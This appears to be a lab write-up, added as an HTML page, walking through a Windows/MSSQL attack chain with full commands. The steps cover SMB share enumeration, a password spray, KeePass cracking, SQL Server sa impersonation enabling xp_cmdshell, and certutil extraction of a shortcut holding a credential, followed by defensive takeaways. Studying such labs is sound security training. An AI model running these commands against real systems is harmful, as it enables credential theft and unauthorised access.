@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>New Hire: KeePass crack to SQL Server impersonation to sysadmin credential</title>
+  <meta name="description" content="A HackSmarterLabs Windows lab: enumerate an open SMB share to find new-hire onboarding documents, crack a KeePass database, escalate through SQL Server's EXECUTE AS LOGIN to reach a Windows service account, then parse a stored SSH shortcut to recover its plaintext password.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">New Hire</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Easy</span>
+    <span class="ph-badge ph-badge-fill">Windows / MSSQL</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>New Hire: KeePass crack to SQL Server impersonation to sysadmin credential</h1>
+  <p class="dek">A corporate onboarding workflow leaves new-employee documents and a KeePass database on world-readable SMB shares. The database holds an IT admin's Windows password, and that account can connect to a local SQL Server Express instance via Windows Authentication. A misconfigured impersonation grant lets any authenticated user become the disabled <code>sa</code> login, enabling <code>xp_cmdshell</code> as the SQL Server service account. That account turns out to be a local Windows user whose credential is stored in an SSH shortcut sitting in their Documents folder.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: New Hire (Easy)</span>
+    <span class="pill">Category: Windows / MSSQL</span>
+    <span class="pill">Tools: netexec, evil-winrm, john, kpcli, sqlcmd</span>
+    <span class="pill">Platform: Windows Server 2022</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> No starting credentials. Target is a Windows Server 2022 workgroup machine at <code>10.0.29.220</code>. The goal is to recover the password of the local <code>sysadmin</code> account. SMB is open with signing disabled, WinRM (5985) and RDP (3389) are reachable. Anonymous enumeration is the starting point.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">HR Share</div>
+        <div class="ac-sub">anon SMB enum</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">KeePass DB</div>
+        <div class="ac-sub">IT share access</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">Master Key</div>
+        <div class="ac-sub">rockyou crack</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">WinRM Shell</div>
+        <div class="ac-sub">fred.green creds</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">SQL Escalation</div>
+        <div class="ac-sub">EXECUTE AS sa</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">sysadmin Pass</div>
+        <div class="ac-sub">SSH shortcut</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">KeePass 1.x offline cracking</div>
+        <p>KeePass 1.x stores credentials in an AES-encrypted <code>.kdb</code> file protected by a master password. The <code>keepass2john</code> utility extracts a crackable hash from the file header. That hash encodes the AES transform seed, iteration count, and a verification block, so a correct password guess can be confirmed without fully decrypting the database. With 600,000 AES rounds per guess the hash is slow, but short common passwords still fall to <code>rockyou.txt</code> in seconds. Once the master password is known, <code>kpcli</code> or the <code>File::KeePass</code> Perl module reads every stored entry in plaintext.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">SQL Server Windows Authentication and impersonation</div>
+        <p>SQL Server supports two authentication modes: SQL logins (username + password stored in the instance) and Windows Authentication (the OS token of the connecting user). When <code>BUILTIN\Users</code> is a SQL Server login, every local Windows account can connect without a SQL password. The <code>EXECUTE AS LOGIN</code> statement lets a SQL principal impersonate another login for the duration of a session. If <code>GRANT IMPERSONATE ON LOGIN::sa TO [user]</code> was issued (or the BUILTIN\Users group received it), any Windows user can step into the <code>sa</code> context and gain sysadmin rights, even when <code>sa</code> itself is disabled for direct login.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">xp_cmdshell and SQL Server service accounts</div>
+        <p><code>xp_cmdshell</code> is a SQL Server extended stored procedure that spawns a cmd.exe child process and returns its output as a result set. It runs under the SQL Server service account, not the connected user's token. When the service is configured to run as a named Windows user (rather than NT AUTHORITY\SYSTEM or a managed service account), that user's credentials are whatever the service was installed with, and they may be reused elsewhere or stored in discoverable locations. Enabling <code>xp_cmdshell</code> as a sysadmin gives full OS-level command execution as that service account identity.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">Windows Shell Link (.lnk) files</div>
+        <p>A <code>.lnk</code> shortcut stores the full target path and argument string passed to the executable when the shortcut is launched. Users sometimes create SSH shortcuts that embed the connection command line, including <code>-p PORT</code> or other parameters. Those arguments are readable from the binary with <code>strings</code>, <code>pylnk</code>, or by parsing the LNK binary structure directly. A shortcut in a user's Documents folder is often world-readable by that user's service account process, making it a low-noise credential store if no one audits shortcut arguments.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Walkthrough</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Anonymous SMB enumeration</div>
+          <p>A quick nmap scan confirms the usual Windows set: 135, 139, 445 (SMB), 3389 (RDP), 5985 (WinRM), and a high dynamic MSRPC port. SMB signing is disabled, which is worth noting for relay attacks. Anonymous <code>smbclient</code> lists four shares: <code>ADMIN$</code>, <code>C$</code>, <code>IPC$</code>, and two non-default shares, <code>HR</code> and <code>IT</code>.</p>
+          <pre><code>smbclient -L //10.0.29.220 -N</code></pre>
+          <p>The <code>HR</code> share is readable without credentials. It contains four files: <code>employees.eml</code>, <code>New_Employees.pdf</code>, <code>PerformanceReport.pdf</code>, and <code>Recommendation.doc</code>. The email is the key artifact: an IT admin wrote to HR confirming that new employee accounts were created with a shared temporary password. The PDF names the four new hires and their departments.</p>
+          <pre><code>smbclient //10.0.29.220/HR -N -c "get employees.eml; get New_Employees.pdf"</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Spray the new-hire accounts and reach the IT share</div>
+          <p>The PDF names four employees. Common corporate username formats give eight candidates to test against the temporary password from the email. <code>netexec smb --continue-on-success</code> sweeps them all in one pass.</p>
+          <pre><code>netexec smb 10.0.29.220 -u users.txt -p 'MegaCorp2026!' --continue-on-success</code></pre>
+          <p>All eight authenticate. Two of them, <code>tim.torner</code> and <code>jose.castillo</code>, come back without the <code>(Guest)</code> annotation, indicating real local accounts rather than guest-mapped sessions. Either account has read access to the <code>IT</code> share, which the anonymous listing showed as restricted.</p>
+          <p>The IT share contains a KeePass 1.x database (<code>Database.kdb</code>), a PsExec binary, PuTTY, an Adobe Reader installer, and a few PDF documents. The KeePass file is the target.</p>
+          <pre><code>smbclient //10.0.29.220/IT -U 'tim.torner%MegaCorp2026!' -c "get Database.kdb"</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Crack the KeePass master password</div>
+          <p><code>keepass2john</code> extracts a hash from the KDB file. The format tag is <code>$keepass$*1*600000*...</code>, version 1 with 600,000 AES transform rounds. That is fast enough for a dictionary attack on common passwords.</p>
+          <pre><code>keepass2john Database.kdb > keepass.hash
+john keepass.hash --wordlist=/usr/share/wordlists/rockyou.txt</code></pre>
+          <p>John cracks the master password in roughly one second. With the master password known, the Perl <code>File::KeePass</code> module or <code>kpcli</code> unlocks the database and dumps every entry. The <code>Windows</code> group holds three entries: one for <code>Fred Green</code> (the IT admin who wrote the email) containing his Windows account password, and two blank-titled entries for <code>testaccount</code> and <code>legacyadmin</code>.</p>
+          <pre><code>perl -MFile::KeePass -e '
+my $k = File::KeePass->new;
+$k->load_db("Database.kdb", "MASTER_PASSWORD");
+$k->unlock;
+for my $g (@{$k->groups}) {
+  for my $e (@{$g->{entries}}) {
+    next if $e->{title} eq "Meta-Info";
+    printf "Title: %s | User: %s | Pass: %s\n",
+      $e->{title}//"", $e->{username}//"", $e->{password}//"";
+  }
+}'</code></pre>
+          <p>Spray the extracted passwords against <code>fred.green</code> to confirm which credential is his Windows account password. <code>netexec winrm</code> immediately shows <code>(Pwn3d!)</code>, meaning fred.green is in the Remote Management Users group.</p>
+          <div class="notebook">
+            <span class="tag">KeePass 1.x vs 2.x</span>
+            <p><code>pykeepass</code> only supports KDBX (KeePass 2.x) and throws <code>HeaderChecksumError</code> on a .kdb file. Use <code>File::KeePass</code> from CPAN or <code>kpcli</code> instead. Note that <code>kpcli</code>'s <code>show</code> command silently skips entries with blank titles; the Perl one-liner above dumps everything regardless of title.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Enumerate SQL Server as fred.green</div>
+          <p>A WinRM session reveals C:\ contains a <code>SQL2025</code> directory, confirming SQL Server is installed. Port 1433 is filtered externally but reachable on loopback. <code>sqlcmd</code> is on the path and connects via Windows Authentication (no password argument needed).</p>
+          <pre><code>sqlcmd -S localhost\SQLEXPRESS -No -Q "SELECT @@SERVERNAME, @@VERSION"</code></pre>
+          <p>The instance is <code>WIN-0MTGMLVOBBO\SQLEXPRESS</code>. Only four system databases exist (no custom application data). The login list is small: <code>BUILTIN\Users</code> (Windows group, public access), <code>sa</code> (SQL login, disabled), and <code>WIN-0MTGMLVOBBO\fred.green</code> (Windows login, explicitly added). Check fred.green's impersonation rights:</p>
+          <pre><code>sqlcmd -S localhost\SQLEXPRESS -No -Q "
+SELECT HAS_PERMS_BY_NAME('sa', 'LOGIN', 'IMPERSONATE') AS can_impersonate_sa"</code></pre>
+          <p>The result is <code>1</code>. Fred can step into the disabled <code>sa</code> account, which carries the <code>sysadmin</code> role.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">Escalate to sysadmin via EXECUTE AS LOGIN</div>
+          <p><code>EXECUTE AS LOGIN = 'sa'</code> elevates the session to sysadmin for the remainder of the batch. From there, enable <code>xp_cmdshell</code> and check the OS identity it runs under.</p>
+          <pre><code>sqlcmd -S localhost\SQLEXPRESS -No -Q "
+EXECUTE AS LOGIN = 'sa';
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+REVERT"</code></pre>
+          <p>The command returns <code>win-0mtgmlvobbo\sysadmin</code>. The SQL Server service was installed to run as the local <code>sysadmin</code> Windows account. All subsequent <code>xp_cmdshell</code> commands execute in that user's context.</p>
+          <div class="notebook">
+            <span class="tag">Service account identity</span>
+            <p>The <code>sysadmin</code> SQL Server role and the <code>sysadmin</code> Windows local account are separate things here. The impersonation escalates within SQL Server to the sysadmin role; the fact that OS commands then run as the Windows user named <code>sysadmin</code> is because the service itself was installed under that account.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">6</div>
+        <div class="step-body">
+          <div class="step-title">Read the sysadmin's SSH shortcut</div>
+          <p>Enumerate sysadmin's profile through <code>xp_cmdshell</code>. The Documents folder contains a single file: <code>ssh.lnk</code>, dated a day after the account was created.</p>
+          <pre><code>EXECUTE AS LOGIN = 'sa';
+EXEC xp_cmdshell 'dir C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\';
+REVERT</code></pre>
+          <p>Base64-encode the binary file to exfiltrate it cleanly over the text-only <code>xp_cmdshell</code> channel:</p>
+          <pre><code>EXECUTE AS LOGIN = 'sa';
+EXEC xp_cmdshell 'certutil -encode
+  C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.lnk
+  C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.b64
+  &amp; type C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.b64';
+REVERT</code></pre>
+          <p>Decode the base64 locally and run <code>strings -e l</code> (UTF-16 LE scan, the native encoding for Windows LNK argument fields) on the resulting binary. The LNK argument block reads:</p>
+          <pre><code>C:\Windows\System32\OpenSSH#admin@10.0.0.1 -p [REDACTED]</code></pre>
+          <p>The argument string stored in the shortcut is the password the sysadmin account was configured with. Verify it immediately against SMB and WinRM:</p>
+          <pre><code>netexec winrm 10.0.29.220 -u sysadmin -p '[REDACTED]'</code></pre>
+          <p>Both services authenticate and WinRM shows <code>(Pwn3d!)</code>, confirming the recovered password is correct.</p>
+          <div class="notebook">
+            <span class="tag">Profile path with machine name suffix</span>
+            <p>The sysadmin account's profile is at <code>C:\Users\sysadmin.WIN-0MTGMLVOBBO\</code>, not <code>C:\Users\sysadmin\</code>. Windows appends the machine name when a profile directory collision occurred at account creation time. If <code>dir C:\Users\sysadmin\</code> comes back empty or access-denied, check for the suffixed variant with <code>dir C:\Users\sysadmin*</code>.</p>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Key Takeaways</h2>
+    <div class="takeaways">
+      <div class="takeaway">
+        <div class="takeaway-num">1</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">HR shares are credential pre-staging</div>
+          <p>Placing new-hire onboarding materials on an anonymously readable share means any unauthenticated attacker on the network can read the temporary password before the employees log in and change it. The usual fix is to require authentication before the HR share is readable, or deliver onboarding documents through an authenticated intranet portal instead of SMB.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">2</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">KeePass files need a strong master password</div>
+          <p>A KeePass database on a network share is an encrypted credential vault, but its security reduces to the strength of the master password. A word found in <code>rockyou.txt</code> falls in under two seconds even at 600,000 AES rounds. Using a passphrase of four or more random words, combined with a key file stored separately from the database, makes offline cracking impractical.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">3</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">SQL Server impersonation rights deserve the same review as sysadmin grants</div>
+          <p><code>GRANT IMPERSONATE ON LOGIN</code> is effectively a sysadmin grant if the target login holds the sysadmin role. It does not appear in the standard <code>sys.server_role_members</code> view, so it is easy to miss in a permissions audit. Review <code>sys.server_permissions</code> for <code>IMPERSONATE</code> grants, particularly those pointing at <code>sa</code> or any other sysadmin login.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">4</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Service account credentials appear in unexpected places</div>
+          <p>When a Windows service runs as a named local user, that account's home profile accumulates artifacts from the service's operation: shortcuts, scripts, cached files, and browser history. A shortcut that embeds a credential in its argument string is invisible to most DLP tooling and survives credential rotations if the shortcut is never updated. Rotate service account passwords on a schedule and audit the account's profile directory for files that reference them.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <footer class="page-footer">
+    <p>HackSmarterLabs &middot; New Hire &middot; Writeup by <a href="../index.html">kali-mx</a></p>
+  </footer>
+
+</div>
+</body>
+</html>
